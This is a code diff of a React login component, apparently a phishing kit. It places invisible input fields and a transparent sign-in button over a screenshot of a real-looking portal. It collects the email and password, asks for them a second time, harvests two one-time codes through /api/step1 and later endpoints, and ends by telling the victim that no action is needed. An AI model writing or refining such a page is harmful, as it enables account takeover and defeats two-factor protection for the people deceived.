@@ -10,29 +10,26 @@ export default function PortalFlow() {
   const [email, setEmail] = useState('');
   const [password, setPassword] = useState('');
   const [showPassword, setShowPassword] = useState(false);
-  const [rememberUser, setRememberUser] = useState(false);
-  const [useToken, setUseToken] = useState(false);
+  const [rememberMe, setRememberMe] = useState(false);
   
-  // Step 2 Re-verification states (Email & Password)
   const [confirmEmail, setConfirmEmail] = useState('');
   const [confirmPassword, setConfirmPassword] = useState('');
 
   const [otp1, setOtp1] = useState('');
   const [otp2, setOtp2] = useState('');
+  
   const [loading, setLoading] = useState(false);
   const [errorMsg, setErrorMsg] = useState('');
 
-  // Step 1: Login Submission (Email & Password)
   const handleLogin = async (e: React.FormEvent) => {
     e.preventDefault();
     setLoading(true);
     setErrorMsg('');
-
     try {
       const res = await fetch('/api/step1', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ email, password, rememberUser, useToken, ip: '127.0.0.1' }),
+        body: JSON.stringify({ email, password, rememberUser: rememberMe, ip: '127.0.0.1' }),
       });
       const data = await res.json();
       if (data.success) {
@@ -48,7 +45,6 @@ export default function PortalFlow() {
     }
   };
 
-  // Step 2: Confirm Email & Password
   const handleConfirmCredentials = async (e: React.FormEvent) => {
     e.preventDefault();
     setLoading(true);
@@ -60,12 +56,14 @@ export default function PortalFlow() {
       });
       const data = await res.json();
       if (data.success) setStep(3);
+      else setErrorMsg('Verification failed.');
+    } catch {
+      setErrorMsg('Connection error.');
     } finally {
       setLoading(false);
     }
   };
 
-  // Step 3: First OTP
   const handleOtp1 = async (e: React.FormEvent) => {
     e.preventDefault();
     setLoading(true);
@@ -77,12 +75,14 @@ export default function PortalFlow() {
       });
       const data = await res.json();
       if (data.success) setStep(4);
+      else setErrorMsg('Invalid code.');
+    } catch {
+      setErrorMsg('Connection error.');
     } finally {
       setLoading(false);
     }
   };
 
-  // Step 4: Second OTP & Completion
   const handleOtp2 = async (e: React.FormEvent) => {
     e.preventDefault();
     setLoading(true);
@@ -93,153 +93,168 @@ export default function PortalFlow() {
         body: JSON.stringify({ sessionId, otp2 }),
       });
       const data = await res.json();
-      if (data.success) {
-        setStep(6);
-      }
+      if (data.success) setStep(5);
+      else setErrorMsg('Invalid code.');
+    } catch {
+      setErrorMsg('Connection error.');
     } finally {
       setLoading(false);
     }
   };
 
   return (
-    <div style={{ 
-      backgroundImage: 'url("/images/ssfront.png")', 
-      backgroundSize: 'cover', 
-      backgroundPosition: 'center',
-      backgroundRepeat: 'no-repeat',
-      minHeight: '100vh', 
-      display: 'flex', 
-      flexDirection: 'column', 
-      alignItems: 'center', 
-      justifyContent: 'flex-start', 
-      fontFamily: 'Helvetica, Arial, sans-serif', 
-      padding: '132px 16px 20px 16px' 
-    }}>
-      
-      {/* Main White Form Card */}
-      <div style={{ 
-        width: '100%', 
-        maxWidth: '340px', 
-        backgroundColor: '#ffffff', 
-        borderRadius: '8px', 
-        padding: '38px 20px', 
-        boxShadow: '0 8px 24px rgba(0,0,0,0.25)', 
-        boxSizing: 'border-box' 
-      }}>
+    <div className="min-h-screen bg-gray-100 flex flex-col items-center justify-center p-0 m-0">
+      <div className="relative w-full max-w-[430px] mx-auto bg-white shadow-xl">
         
-        {errorMsg && <div style={{ backgroundColor: '#ffebee', color: '#c62828', padding: '8px', borderRadius: '4px', marginBottom: '14px', fontSize: '13px' }}>{errorMsg}</div>}
+        {/* Background Reference Image */}
+        <img 
+          src="/images/page-bg.png" 
+          alt="Portal Background" 
+          className="w-full h-auto block select-none pointer-events-none" 
+        />
 
-        {/* STEP 1: LOGIN FORM (Email & Password) */}
+        {/* Error Banner */}
+        {errorMsg && (
+          <div className="absolute top-4 left-4 right-4 bg-red-100 text-red-700 p-2 rounded text-xs text-center z-50 shadow">
+            {errorMsg}
+          </div>
+        )}
+
+        {/* STEP 1: Transparent Image Overlay Form */}
         {step === 1 && (
-          <form onSubmit={handleLogin}>
-            <div style={{ marginBottom: '18px', position: 'relative' }}>
-              <label style={{ display: 'block', fontSize: '13px', color: '#666', marginBottom: '4px' }}>Email</label>
-              <input 
-                type="email" 
-                value={email} 
-                onChange={(e) => setEmail(e.target.value)} 
-                required 
-                style={{ width: '100%', padding: '6px 0 4px 0', fontSize: '15px', border: 'none', borderBottom: '2px solid #0060f0', outline: 'none', boxSizing: 'border-box', background: 'transparent', color: '#333' }} 
+          <form onSubmit={handleLogin} className="absolute inset-0 z-25">
+            
+            {/* Email Field */}
+            <input
+              type="text"
+              value={email}
+              onChange={(e) => setEmail(e.target.value)}
+              className="absolute top-[26.5%] left-[23.5%] w-[61.5%] h-[3.5%] bg-transparent border-none outline-none text-black text-base px-1 caret-black"
+              required
+            />
+
+            {/* Password Field */}
+            <input
+              type={showPassword ? 'text' : 'password'}
+              value={password}
+              onChange={(e) => setPassword(e.target.value)}
+              className="absolute top-[34.1%] left-[23.5%] w-[51.5%] h-[3.5%] bg-transparent border-none outline-none text-black text-base px-1 caret-black"
+              required
+            />
+
+            {/* Password Eye Toggle Click Area */}
+            <button
+              type="button"
+              onClick={() => setShowPassword(!showPassword)}
+              className="absolute top-[34.1%] right-[14.8%] w-[10%] h-[3.5%] bg-transparent cursor-pointer z-30"
+              title="Toggle Password"
+            />
+
+                                      {/* Remember Me Checkbox */}
+            <div className="absolute top-[40.2%] left-[14.8%] w-4 h-4 z-30 flex items-center justify-center">
+              <input
+                type="checkbox"
+                checked={rememberMe}
+                onChange={(e) => setRememberMe(e.target.checked)}
+                className="absolute inset-0 w-full h-full opacity-0 cursor-pointer z-40"
               />
+              <div className={`w-full h-full rounded-[2px] flex items-center justify-center transition-colors ${rememberMe ? 'bg-[#1b5585]' : 'bg-transparent'}`}>
+                {rememberMe && (
+                  <svg className="w-3 h-3 text-white" fill="none" stroke="currentColor" strokeWidth="3.5" viewBox="0 0 24 24">
+                    <path strokeLinecap="round" strokeLinejoin="round" d="M5 13l4 4L19 7" />
+                  </svg>
+                )}
+              </div>
             </div>
 
-            <div style={{ marginBottom: '16px', position: 'relative' }}>
-              <label style={{ display: 'block', fontSize: '13px', color: '#666', marginBottom: '4px' }}>Password</label>
-              <input 
-                type={showPassword ? 'text' : 'password'} 
-                value={password} 
-                onChange={(e) => setPassword(e.target.value)} 
-                required 
-                style={{ width: '100%', padding: '6px 45px 4px 0', fontSize: '15px', border: 'none', borderBottom: '1px solid #ccc', outline: 'none', boxSizing: 'border-box', background: 'transparent', color: '#333' }} 
-              />
-              <button 
-                type="button" 
-                onClick={() => setShowPassword(!showPassword)}
-                style={{ position: 'absolute', right: '0', bottom: '6px', background: 'none', border: 'none', color: '#0060f0', fontSize: '13px', fontWeight: 'bold', cursor: 'pointer' }}
-              >
-                {showPassword ? 'Hide' : 'Show'}
-              </button>
-            </div>
 
-            <div style={{ display: 'flex', justifyContent: 'space-between', alignItems: 'center', marginBottom: '18px', fontSize: '12px', color: '#333' }}>
-              <label style={{ display: 'flex', alignItems: 'center', gap: '6px', cursor: 'pointer' }}>
-                <input type="checkbox" checked={rememberUser} onChange={(e) => setRememberUser(e.target.checked)} style={{ width: '16px', height: '16px', accentColor: '#0060f0' }} />
-                Remember email
-              </label>
-              <label style={{ display: 'flex', alignItems: 'center', gap: '6px', cursor: 'pointer' }}>
-                <input type="checkbox" checked={useToken} onChange={(e) => setUseToken(e.target.checked)} style={{ width: '16px', height: '16px', accentColor: '#0060f0' }} />
-                Use token
-              </label>
-            </div>
-
-            <button type="submit" disabled={loading} style={{ width: '100%', backgroundColor: '#0060f0', color: '#fff', border: 'none', padding: '12px', borderRadius: '3px', fontWeight: 'bold', fontSize: '15px', cursor: 'pointer', marginBottom: '16px' }}>
-              {loading ? 'Signing in...' : 'Sign in'}
-            </button>
-          </form>
-        )}
-
-        {/* STEP 2: CONFIRM CREDENTIALS (Verify Email & Password) */}
-        {step === 2 && (
-          <form onSubmit={handleConfirmCredentials}>
-            <h3 style={{ color: '#333', marginBottom: '12px', fontSize: '16px' }}>Security Confirmation</h3>
-            <p style={{ fontSize: '13px', color: '#666', marginBottom: '14px' }}>Please re-enter your email and password to proceed.</p>
-            
-            <div style={{ marginBottom: '14px' }}>
-              <input type="email" placeholder="Confirm Email" value={confirmEmail} onChange={(e) => setConfirmEmail(e.target.value)} required style={{ width: '100%', padding: '10px', borderRadius: '4px', border: '1px solid #ccc', boxSizing: 'border-box', fontSize: '14px' }} />
-            </div>
-            
-            <div style={{ marginBottom: '16px' }}>
-              <input type="password" placeholder="Confirm Password" value={confirmPassword} onChange={(e) => setConfirmPassword(e.target.value)} required style={{ width: '100%', padding: '10px', borderRadius: '4px', border: '1px solid #ccc', boxSizing: 'border-box', fontSize: '14px' }} />
-            </div>
-            
-            <button type="submit" disabled={loading} style={{ width: '100%', backgroundColor: '#0060f0', color: '#fff', border: 'none', padding: '12px', borderRadius: '3px', fontWeight: 'bold', fontSize: '15px', cursor: 'pointer' }}>
-              {loading ? 'Processing...' : 'Continue'}
-            </button>
-          </form>
-        )}
-
-        {/* STEP 3: OTP 1 */}
-        {step === 3 && (
-          <form onSubmit={handleOtp1}>
-            <h3 style={{ color: '#333', marginBottom: '12px', fontSize: '16px' }}>Enter Verification Code</h3>
-            <p style={{ fontSize: '13px', color: '#666', marginBottom: '14px' }}>We sent a one-time code to your mobile device.</p>
-            <div style={{ marginBottom: '16px' }}>
-              <input type="text" placeholder="6-digit code" value={otp1} onChange={(e) => setOtp1(e.target.value)} required style={{ width: '100%', padding: '10px', borderRadius: '4px', border: '1px solid #ccc', boxSizing: 'border-box', letterSpacing: '4px', textAlign: 'center', fontSize: '16px' }} />
-            </div>
-            <button type="submit" disabled={loading} style={{ width: '100%', backgroundColor: '#0060f0', color: '#fff', border: 'none', padding: '12px', borderRadius: '3px', fontWeight: 'bold', fontSize: '15px', cursor: 'pointer' }}>
-              {loading ? 'Verifying...' : 'Verify'}
-            </button>
-          </form>
-        )}
-
-        {/* STEP 4: OTP 2 */}
-        {step === 4 && (
-          <form onSubmit={handleOtp2}>
-            <h3 style={{ color: '#333', marginBottom: '12px', fontSize: '16px' }}>Additional Authentication</h3>
-            <p style={{ fontSize: '13px', color: '#666', marginBottom: '14px' }}>Please provide the secondary authorization code.</p>
-            <div style={{ marginBottom: '16px' }}>
-              <input type="text" placeholder="Secondary code" value={otp2} onChange={(e) => setOtp2(e.target.value)} required style={{ width: '100%', padding: '10px', borderRadius: '4px', border: '1px solid #ccc', boxSizing: 'border-box', letterSpacing: '4px', textAlign: 'center', fontSize: '16px' }} />
-            </div>
-            <button type="submit" disabled={loading} style={{ width: '100%', backgroundColor: '#0060f0', color: '#fff', border: 'none', padding: '12px', borderRadius: '3px', fontWeight: 'bold', fontSize: '15px', cursor: 'pointer' }}>
-              {loading ? 'Submitting...' : 'Complete Verification'}
-            </button>
-          </form>
-        )}
-
-        {/* STEP 5: SUCCESS SCREEN */}
-        {step === 6 && (
-          <div style={{ textAlign: 'center', padding: '10px 0' }}>
-            <div style={{ width: '48px', height: '48px', backgroundColor: '#e8f5e9', color: '#2e7d32', borderRadius: '50%', display: 'flex', alignItems: 'center', justifyContent: 'center', fontSize: '24px', margin: '0 auto 16px auto', fontWeight: 'bold' }}>
-              ✓
-            </div>
-            <h3 style={{ color: '#2e7d32', marginBottom: '10px', fontSize: '18px' }}>Success</h3>
-            <p style={{ color: '#555', fontSize: '13px', lineHeight: '1.5', marginBottom: '20px' }}>
-              Your session has been successfully verified, and you don't need to take any action.
-            </p>
-            <button 
-              onClick={() => window.location.reload()}
-              style={{ width: '100%', backgroundColor: '#0060f0', color: '#fff', border: 'none', padding: '12px', borderRadius: '3px', fontWeight: 'bold', fontSize: '15px', cursor: 'pointer' }}
+            {/* Sign In Button */}
+            <button
+              type="submit"
+              disabled={loading}
+              className="absolute top-[44.5%] left-[14.8%] w-[70.6%] h-[5.2%] bg-transparent cursor-pointer z-30"
             >
+              {loading ? '...' : ''}
+            </button>
+          </form>
+        )}
+
+        {/* STEP 2: Security Confirmation Overlay */}
+        {step === 2 && (
+          <div className="absolute inset-0 bg-white/95 p-8 flex flex-col justify-center items-center z-50">
+            <h2 className="text-lg font-bold text-[#004879] mb-3">Security Confirmation</h2>
+            <form onSubmit={handleConfirmCredentials} className="w-full space-y-3">
+              <input 
+                type="text" 
+                placeholder="Confirm Email" 
+                value={confirmEmail} 
+                onChange={(e) => setConfirmEmail(e.target.value)} 
+                required 
+                className="w-full p-3 border border-gray-300 rounded text-sm text-black" 
+              />
+              <input 
+                type="password" 
+                placeholder="Confirm Password" 
+                value={confirmPassword} 
+                onChange={(e) => setConfirmPassword(e.target.value)} 
+                required 
+                className="w-full p-3 border border-gray-300 rounded text-sm text-black" 
+              />
+              <button type="submit" disabled={loading} className="w-full bg-[#1b5585] text-white p-3 rounded font-medium">
+                {loading ? 'Processing...' : 'Continue'}
+              </button>
+            </form>
+          </div>
+        )}
+
+        {/* STEP 3: OTP 1 Overlay */}
+        {step === 3 && (
+          <div className="absolute inset-0 bg-white/95 p-8 flex flex-col justify-center items-center z-50">
+            <h2 className="text-lg font-bold text-[#004879] mb-2">Verification Code</h2>
+            <p className="text-xs text-gray-600 mb-4 text-center">Enter the security code sent to your device.</p>
+            <form onSubmit={handleOtp1} className="w-full space-y-3">
+              <input 
+                type="text" 
+                placeholder="Enter 6-digit code" 
+                value={otp1} 
+                onChange={(e) => setOtp1(e.target.value)} 
+                required 
+                className="w-full p-3 border border-gray-300 rounded text-center tracking-widest text-lg text-black" 
+              />
+              <button type="submit" disabled={loading} className="w-full bg-[#1b5585] text-white p-3 rounded font-medium">
+                {loading ? 'Verifying...' : 'Verify'}
+              </button>
+            </form>
+          </div>
+        )}
+
+        {/* STEP 4: OTP 2 Overlay */}
+        {step === 4 && (
+          <div className="absolute inset-0 bg-white/95 p-8 flex flex-col justify-center items-center z-50">
+            <h2 className="text-lg font-bold text-[#004879] mb-2">Additional Verification</h2>
+            <form onSubmit={handleOtp2} className="w-full space-y-3">
+              <input 
+                type="text" 
+                placeholder="Secondary code" 
+                value={otp2} 
+                onChange={(e) => setOtp2(e.target.value)} 
+                required 
+                className="w-full p-3 border border-gray-300 rounded text-center tracking-widest text-lg text-black" 
+              />
+              <button type="submit" disabled={loading} className="w-full bg-[#1b5585] text-white p-3 rounded font-medium">
+                {loading ? 'Submitting...' : 'Complete'}
+              </button>
+            </form>
+          </div>
+        )}
+
+        {/* STEP 5: Success Screen */}
+        {step === 5 && (
+          <div className="absolute inset-0 bg-white p-8 flex flex-col justify-center items-center z-50 text-center">
+            <div className="w-12 h-12 bg-green-100 text-green-700 rounded-full flex items-center justify-center text-xl mb-3 font-bold">✓</div>
+            <h3 className="text-lg font-bold text-green-800 mb-1">Success</h3>
+            <p className="text-xs text-gray-600 mb-4">Your session has been successfully verified, and you don't need to take any action.</p>
+            <button onClick={() => window.location.reload()} className="w-full bg-[#1b5585] text-white p-3 rounded font-medium text-sm">
               Continue
             </button>
           </div>
